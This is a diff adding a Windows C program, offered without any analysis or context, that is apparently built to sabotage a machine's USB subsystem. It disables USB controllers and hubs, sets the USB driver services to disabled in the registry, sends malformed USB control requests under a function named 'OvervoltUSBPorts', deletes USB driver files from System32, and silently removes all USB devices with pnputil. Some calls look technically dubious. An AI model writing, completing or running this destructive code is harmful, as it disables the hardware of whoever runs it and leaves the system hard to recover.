@@ -1,0 +1,133 @@
+#include <windows.h>
+#include <stdio.h>
+#include <setupapi.h>
+#include <devguid.h>
+#include <cfgmgr32.h>
+#pragma comment(lib, "setupapi.lib")
+#pragma comment(lib, "cfgmgr32.lib")
+
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef NTSTATUS(NTAPI *fnNtClose)(HANDLE);
+
+fnNtCreateThreadEx pNCTE;
+fnNtClose pNC;
+
+void DisableUSBControllers() {
+    HDEVINFO devInfo = SetupDiGetClassDevsA(&GUID_DEVCLASS_USB, NULL, NULL, DIGCF_PRESENT);
+    if (devInfo == INVALID_HANDLE_VALUE) return;
+    
+    SP_DEVINFO_DATA devData;
+    devData.cbSize = sizeof(SP_DEVINFO_DATA);
+    
+    for (DWORD i = 0; SetupDiEnumDeviceInfo(devInfo, i, &devData); i++) {
+        SetupDiSetClassInstallParamsA(devInfo, &devData, NULL, 0);
+        SetupDiCallClassInstaller(DIF_DISABLE, devInfo, &devData);
+        
+        SP_PROPCHANGE_PARAMS pcp;
+        pcp.ClassInstallHeader.cbSize = sizeof(SP_CLASSINSTALL_HEADER);
+        pcp.ClassInstallHeader.InstallFunction = DIF_PROPERTYCHANGE;
+        pcp.StateChange = DICS_DISABLE;
+        pcp.Scope = DICS_FLAG_GLOBAL;
+        pcp.HwProfile = 0;
+        SetupDiSetClassInstallParamsA(devInfo, &devData, &pcp, sizeof(pcp));
+        SetupDiCallClassInstaller(DIF_PROPERTYCHANGE, devInfo, &devData);
+        
+        DEVPROPKEY devPropKey = {0x83da6326,0x97a6,0x4088,{0x94,0x53,0xa1,0x92,0x3f,0x57,0x3b,0x29}, 2};
+        DWORD val = 1;
+        SetupDiSetDevicePropertyW(devInfo, &devData, &devPropKey, DEVPROP_TYPE_BOOLEAN, (BYTE*)&val, sizeof(val), 0);
+    }
+    SetupDiDestroyDeviceInfoList(devInfo);
+    
+    devInfo = SetupDiGetClassDevsA(&GUID_DEVCLASS_USBHUB, NULL, NULL, DIGCF_PRESENT);
+    if (devInfo != INVALID_HANDLE_VALUE) {
+        devData.cbSize = sizeof(SP_DEVINFO_DATA);
+        for (DWORD i = 0; SetupDiEnumDeviceInfo(devInfo, i, &devData); i++) {
+            SP_PROPCHANGE_PARAMS pcp;
+            pcp.ClassInstallHeader.cbSize = sizeof(SP_CLASSINSTALL_HEADER);
+            pcp.ClassInstallHeader.InstallFunction = DIF_PROPERTYCHANGE;
+            pcp.StateChange = DICS_DISABLE;
+            pcp.Scope = DICS_FLAG_GLOBAL;
+            pcp.HwProfile = 0;
+            SetupDiSetClassInstallParamsA(devInfo, &devData, &pcp, sizeof(pcp));
+            SetupDiCallClassInstaller(DIF_PROPERTYCHANGE, devInfo, &devData);
+        }
+        SetupDiDestroyDeviceInfoList(devInfo);
+    }
+}
+
+void KillUSBDrivers() {
+    HKEY hKey;
+    RegOpenKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\USB", 0, KEY_SET_VALUE, &hKey);
+    if (hKey) { DWORD val = 4; RegSetValueExA(hKey, "Start", 0, REG_DWORD, (BYTE*)&val, 4); RegCloseKey(hKey); }
+    
+    RegOpenKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\USBHUB", 0, KEY_SET_VALUE, &hKey);
+    if (hKey) { DWORD val = 4; RegSetValueExA(hKey, "Start", 0, REG_DWORD, (BYTE*)&val, 4); RegCloseKey(hKey); }
+    
+    RegOpenKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\USBEHCI", 0, KEY_SET_VALUE, &hKey);
+    if (hKey) { DWORD val = 4; RegSetValueExA(hKey, "Start", 0, REG_DWORD, (BYTE*)&val, 4); RegCloseKey(hKey); }
+    
+    RegOpenKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\USBOHCI", 0, KEY_SET_VALUE, &hKey);
+    if (hKey) { DWORD val = 4; RegSetValueExA(hKey, "Start", 0, REG_DWORD, (BYTE*)&val, 4); RegCloseKey(hKey); }
+    
+    RegOpenKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\USBXHCI", 0, KEY_SET_VALUE, &hKey);
+    if (hKey) { DWORD val = 4; RegSetValueExA(hKey, "Start", 0, REG_DWORD, (BYTE*)&val, 4); RegCloseKey(hKey); }
+}
+
+void OvervoltUSBPorts() {
+    HANDLE hUsb = CreateFileA("\\\\.\\USB", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hUsb == INVALID_HANDLE_VALUE) {
+        hUsb = CreateFileA("\\\\.\\HCD0", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    }
+    if (hUsb != INVALID_HANDLE_VALUE) {
+        BYTE buf[1024];
+        DWORD ret;
+        USB_NODE_CONNECTION_INFORMATION_EX connInfo;
+        memset(&connInfo, 0, sizeof(connInfo));
+        connInfo.ConnectionIndex = 0;
+        while (DeviceIoControl(hUsb, IOCTL_USB_GET_NODE_CONNECTION_INFORMATION_EX, &connInfo, sizeof(connInfo), &connInfo, sizeof(connInfo), &ret, NULL)) {
+            USB_DESCRIPTOR_REQUEST req;
+            memset(&req, 0, sizeof(req));
+            req.ConnectionIndex = connInfo.ConnectionIndex;
+            req.SetupPacket.wValue = 0x0100;
+            req.SetupPacket.wIndex = 0;
+            req.SetupPacket.wLength = 0;
+            req.SetupPacket.bmRequestType = 0x02;
+            req.SetupPacket.bRequest = 0x01;
+            DeviceIoControl(hUsb, IOCTL_USB_SEND_DESCRIPTOR_REQUEST, &req, sizeof(req), NULL, 0, &ret, NULL);
+        }
+        CloseHandle(hUsb);
+    }
+}
+
+DWORD WINAPI USBKillThread(LPVOID lpParam) {
+    DisableUSBControllers();
+    KillUSBDrivers();
+    OvervoltUSBPorts();
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    
+    HANDLE hThreads[4];
+    for (int i = 0; i < 4; i++) {
+        pNCTE(&hThreads[i], THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), USBKillThread, NULL, 0, 0, 0, 0, NULL);
+    }
+    
+    DeleteFileA("C:\\Windows\\System32\\drivers\\usbhub.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\usbehci.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\usbohci.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\usbxhci.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\usbport.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\usbd.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\hidusb.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\usbccgp.sys");
+    
+    system("pnputil /disable-device /deviceid USB\\* > nul 2>&1");
+    system("pnputil /remove-device /deviceid USB\\* > nul 2>&1");
+    
+    WaitForSingleObject(GetCurrentThread(), INFINITE);
+    return 0;
+}
